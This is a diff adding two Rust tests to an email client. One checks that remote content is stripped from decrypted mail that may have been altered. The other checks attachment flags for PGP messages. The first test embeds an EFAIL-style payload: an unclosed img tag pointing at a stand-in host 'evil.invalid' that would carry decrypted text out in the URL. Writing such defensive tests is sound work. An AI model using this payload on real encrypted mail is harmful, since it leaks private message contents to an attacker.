@@ -663,3 +663,36 @@ fn prefer_plain_takes_the_text_version_where_there_is_one() {
     assert!(super::reader_body(both.as_bytes(), false).contains("<b>Bold words</b>"));
     assert!(super::reader_body(html_only.as_bytes(), true).contains("<b>Bold words</b>"));
 }
+
+/// Decrypted mail that may have been altered has no address left to
+/// load anything from, and nothing the reader does brings one back.
+#[test]
+fn a_message_that_may_be_altered_keeps_no_remote_content() {
+    let body = "<p>Meet at noon.</p><img src=\"http://evil.invalid/?a=";
+    let body = format!("{body}secret\"><img src='data:image/gif;base64,R0lGOD'>");
+    let shut = super::without_remote(&body);
+    assert!(!shut.contains("evil.invalid"), "{shut}");
+    assert!(shut.contains("Meet at noon.") && shut.contains("data:image/gif"));
+    assert!(shut.contains(super::NO_REMOTE_MARK));
+}
+
+/// Only a message opened out of its protection corrects what the list says
+/// of its files: any other keeps what its server said.
+#[test]
+fn only_a_protected_message_says_what_files_it_held() {
+    use crate::worker::WorkerEvent;
+    let found = |check: &crate::models::SenderCheck, has| {
+        super::files_found(None, (1, "INBOX", 7), 7, check, has)
+    };
+    let mut check = crate::models::SenderCheck::default();
+    assert!(found(&check, true).is_none());
+    check.pgp = Some(Default::default());
+    assert!(matches!(
+        found(&check, true),
+        Some(WorkerEvent::HasAttachments { message_id: 7, .. })
+    ));
+    assert!(matches!(
+        found(&check, false),
+        Some(WorkerEvent::NoAttachments { message_id: 7, .. })
+    ));
+}
